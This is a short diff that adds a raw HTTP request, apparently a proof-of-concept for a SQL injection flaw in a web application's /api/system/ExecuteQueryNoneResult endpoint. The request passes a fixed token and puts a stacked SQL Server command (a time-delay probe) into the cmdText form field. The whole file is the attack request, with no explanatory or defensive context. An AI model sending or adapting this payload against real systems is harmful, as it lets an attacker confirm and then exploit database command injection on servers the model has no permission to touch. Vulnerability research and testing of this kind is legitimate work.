@@ -1,0 +1,5 @@
+POST /api/system/ExecuteQueryNoneResult HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+token=zxh&cmdText=;WAITFOR DELAY '0:0:0'--
